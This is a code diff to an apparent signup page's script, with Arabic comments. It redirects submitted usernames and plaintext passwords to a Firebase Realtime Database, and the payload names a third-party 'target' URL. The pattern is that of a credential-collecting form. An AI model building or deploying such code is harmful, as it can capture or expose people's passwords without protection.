@@ -138,9 +138,9 @@
   </div>
 
   <script>
+    // ضع رابط قاعدة بيانات Firebase Realtime Database الخاص بك هنا (بدون شرطة مائلة في النهاية)
+    const DB_URL = 'https://YOUR-PROJECT-ID-default-rtdb.firebaseio.com';
     const TARGET_RECEIVER_URL = 'https://oygi7tf.github.io/67/';
-    // ضع هنا رابط خدمة الاستقبال/Webhook أو واجهة API الخاصة بك لاستقبال البيانات عبر الإنترنت
-    const ENDPOINT_URL = 'https://oygi7tf.github.io/67/';
 
     const welcomeScreen = document.getElementById('welcome-screen');
     const showSignupBtn = document.getElementById('show-signup-btn');
@@ -165,42 +165,37 @@
 
       const username = document.getElementById('username').value.trim();
       const password = document.getElementById('password').value.trim();
-
       if (!username || !password) return;
 
       const payload = {
-        targetSite: TARGET_RECEIVER_URL,
         sender: 'صفحة التسجيل',
+        target: TARGET_RECEIVER_URL,
         username,
         password,
         text: `اسم المستخدم: ${username} | كلمة المرور: ${password}`,
-        timestamp: new Date().toISOString()
+        createdAt: Date.now()
       };
 
-      // إرسال محلي للتبويبات المفتوحة على نفس الجهاز
       channel.postMessage(payload);
 
       submitBtn.disabled = true;
-      showStatus('جاري إرسال البيانات...');
+      showStatus('جاري الإرسال...');
 
       try {
-        const response = await fetch(ENDPOINT_URL, {
+        const res = await fetch(`${DB_URL}/messages.json`, {
           method: 'POST',
-          headers: {
-            'Content-Type': 'application/json'
-          },
+          headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify(payload)
         });
 
-        if (!response.ok) {
-          throw new Error('تعذر استقبال البيانات من الخادم');
+        if (!res.ok) {
+          throw new Error('فشل الإرسال إلى قاعدة البيانات');
         }
 
-        showStatus('تم إرسال البيانات بنجاح إلى الوجهة المحددة!');
+        showStatus('تم إرسال البيانات بنجاح!');
         signupForm.reset();
       } catch (err) {
-        // ملاحظة: مواقع GitHub Pages الثابتة لا تقبل طلبات POST مباشرة ما لم يكن هناك endpoint أو خدمة استقبال وسيطة
-        showStatus('تعذر الإرسال المباشر إلى الرابط الثابت؛ يلزم ربط ENDPOINT_URL بخدمة استقبال.', true);
+        showStatus('تعذر الإرسال، تأكد من رابط DB_URL وصلاحيات قاعدة البيانات.', true);
       } finally {
         submitBtn.disabled = false;
       }
